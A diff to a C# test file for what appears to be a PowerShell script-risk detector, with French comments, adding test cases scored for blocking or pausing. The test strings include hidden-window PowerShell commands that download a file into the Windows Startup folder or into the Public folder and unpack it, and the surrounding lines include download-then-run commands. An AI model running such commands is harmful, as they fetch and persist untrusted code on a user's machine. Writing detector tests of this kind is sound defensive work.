@@ -291,6 +291,12 @@ internal static class ToolTests
             h => h is { Id: "Script.DownloadRun", Score: >= 65 and < 80 }, "pause et décision (pas d'arrêt sur cette seule commande)");
         Script("script téléchargé puis lancé par powershell -File", S("Invoke-Web", "Request ", web, "outil.ps1 -OutFile C:\\Temp\\outil.ps1; powershell -File C:\\Temp\\outil.ps1"),
             false, h => h is { Id: "Script.DownloadRun", Score: 55 }, "pause et décision");
+        // Labo 18/12 (#16) : fichiers téléchargés directement dans le dossier Démarrage (barres doublées), ou dans Public sans fenêtre.
+        string hiddenGet = S("power", "shell.exe -WindowStyle Hidden -Command \"(New-Object System.Net.Web", "Client).Download", "File('", web, "a', '");
+        Script("téléchargement rangé dans le dossier Démarrage", hiddenGet + "C:\\Users\\Bob\\AppData\\Roaming\\\\Microsoft\\\\Windows\\\\Start Menu\\\\Programs\\\\Startup\\\\Essai.bat')\"",
+            false, h => h is { Id: "Script.DownloadStartup", Score: >= 80 }, "bloqué");
+        Script("archive décompressée dans Public, sans fenêtre", hiddenGet + "C:\\Users\\Public\\\\Doc.zip'); [IO.Compression.ZipFile]::ExtractToDirectory('C:\\Users\\Public\\Doc.zip', 'C:\\Users\\Public\\Doc')\"",
+            false, h => h is { Id: "Script.DownloadUnpack", Score: 60 }, "pause et décision");
         Script("consultation d'une page Web", S("Invoke-Web", "Request ", web, " | Select StatusCode"), false, h => h is null, "aucune remarque");
         Script("module qui définit une fonction de téléchargement", S("function Get-Outil { [CmdletBinding()] param($u) Invoke-Web", "Request $u -OutFile $env:TEMP\\a.exe }"),
             true, h => h is null or { Score: < 50 }, "jamais bloqué");
